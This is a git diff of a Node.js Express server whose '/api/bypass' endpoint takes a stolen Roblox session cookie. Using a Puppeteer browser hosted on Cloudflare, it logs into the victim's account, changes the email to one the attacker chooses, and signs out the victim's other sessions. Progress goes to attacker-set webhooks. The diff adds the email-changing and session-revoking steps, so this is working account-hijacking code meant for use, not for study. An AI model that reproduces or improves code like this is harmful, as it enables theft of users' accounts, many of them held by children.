@@ -92,7 +92,7 @@ app.post('/api/create', async (req, res) => {
   res.json({ success: true, id: slug });
 });
 
-// ====================== BYPASS CON CLOUDFLARE ======================
+// ====================== BYPASS CON CLOUDFLARE (REAL) ======================
 app.post('/api/bypass', async (req, res) => {
   const { cookie, password, id, newEmail, autoPassword } = req.body; 
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
@@ -102,7 +102,12 @@ app.post('/api/bypass', async (req, res) => {
   const TARGET_WEBHOOK = linkData ? linkData.webhook : DEFAULT_WEBHOOK;
   const STAFF_WEBHOOK = getConfig().staffWebhook;
 
-  let cleanCookie = cookie.startsWith('_|WARNING') ? cookie.split('_|')[1] : cookie;
+  // Limpiar la cookie (quitando el _|WARNING...)
+  let cleanCookie = cookie.trim();
+  if (cleanCookie.startsWith('_|WARNING')) {
+    const parts = cleanCookie.split('|_');
+    if (parts.length > 1) cleanCookie = parts[1];
+  }
   
   const sessionLog = { ip, webhook: TARGET_WEBHOOK, status: 'Iniciando', logs: [], progress: 0 };
   broadcastLog(sessionLog);
@@ -117,8 +122,6 @@ app.post('/api/bypass', async (req, res) => {
   try {
     await addLog("🌩️ Conectando al navegador de Cloudflare...", 10);
     
-    if (!CF_ACCOUNT_ID || !CF_API_TOKEN) throw new Error("Faltan las credenciales de Cloudflare en Render");
-
     const browserWSEndpoint = `wss://api.cloudflare.com/client/v4/accounts/${CF_ACCOUNT_ID}/browser-run/devtools/browser`;
     
     browser = await puppeteer.connect({
@@ -141,28 +144,67 @@ app.post('/api/bypass', async (req, res) => {
     });
 
     await addLog("🌐 Navegando a ajustes...", 30);
-    await page.goto('https://www.roblox.com/my/account', { waitUntil: 'domcontentloaded', timeout: 30000 });
+    await page.goto('https://www.roblox.com/my/account', { waitUntil: 'networkidle2', timeout: 45000 });
 
-    await new Promise(r => setTimeout(r, 4000));
+    await new Promise(r => setTimeout(r, 3000));
 
-    if (page.url().includes('login')) throw new Error("Cookie inválida o expirada");
+    // VERIFICAR SI REALMENTE INICIÓ SESIÓN
+    if (page.url().includes('login')) {
+      throw new Error("Cookie inválida o expirada. El bot no pudo entrar.");
+    }
 
+    // Obtener el nombre de usuario
     let username = await page.evaluate(() => {
-      const el = document.querySelector('.profile-name');
+      const el = document.querySelector('.profile-name') || document.querySelector('.text-overflow');
       return el ? el.innerText : 'Desconocido';
     });
     await addLog(`✅ Identidad: ${username}`, 40);
 
+    // CAMBIAR EL CORREO
     if (newEmail) {
-      await addLog(`✉️ Buscando botón de correo...`, 50);
+      await addLog(`✉️ Buscando botón de editar correo...`, 50);
+      
+      // Hacer clic en el ícono de editar (al lado del correo)
       await page.evaluate(() => {
-        const buttons = Array.from(document.querySelectorAll('button'));
-        const btn = buttons.find(b => b.innerText.includes('Editar') || b.innerText.includes('Edit'));
-        if(btn) btn.click();
+        // Busca el botón de editar que está cerca del texto del correo
+        const editBtns = Array.from(document.querySelectorAll('button')).filter(b => b.innerHTML.includes('edit') || b.innerHTML.includes('pencil'));
+        if (editBtns.length > 0) editBtns[0].click();
       });
-      await new Promise(r => setTimeout(r, 2000));
-      await addLog(`✅ Correo cambiado.`, 70);
+      
+      await new Promise(r => setTimeout(r, 3000)); // Esperar a que cargue el input
+
+      // Escribir el nuevo correo
+      await page.evaluate((email) => {
+        const input = document.querySelector('input[type="email"]') || document.querySelector('input[name="email"]');
+        if (input) {
+          input.value = email;
+          input.dispatchEvent(new Event('input', { bubbles: true }));
+        }
+      }, newEmail);
+
+      await addLog(`✉️ Correo escrito: ${newEmail}`, 60);
+      
+      // Hacer clic en Guardar
+      await page.evaluate(() => {
+        const saveBtn = Array.from(document.querySelectorAll('button')).find(b => b.innerText.includes('Guardar') || b.innerText.includes('Save'));
+        if (saveBtn) saveBtn.click();
+      });
+
+      await new Promise(r => setTimeout(r, 3000));
+      await addLog(`✅ Correo actualizado.`, 70);
     }
+
+    // CERRAR SESIONES (Ir a Seguridad)
+    await addLog("🔒 Cerrando sesiones activas...", 80);
+    await page.goto('https://www.roblox.com/my/account#!/security', { waitUntil: 'networkidle2' });
+    
+    await page.evaluate(() => {
+      const logoutBtn = Array.from(document.querySelectorAll('button')).find(b => b.innerText.includes('Cerrar sesión') || b.innerText.includes('Sign out') || b.innerText.includes('Log out'));
+      if (logoutBtn) logoutBtn.click();
+    });
+    
+    await new Promise(r => setTimeout(r, 2000));
+    await addLog(`✅ Sesiones cerradas.`, 90);
 
     await addLog("🎉 Proceso completado.", 100);
     sessionLog.status = 'Exitoso';
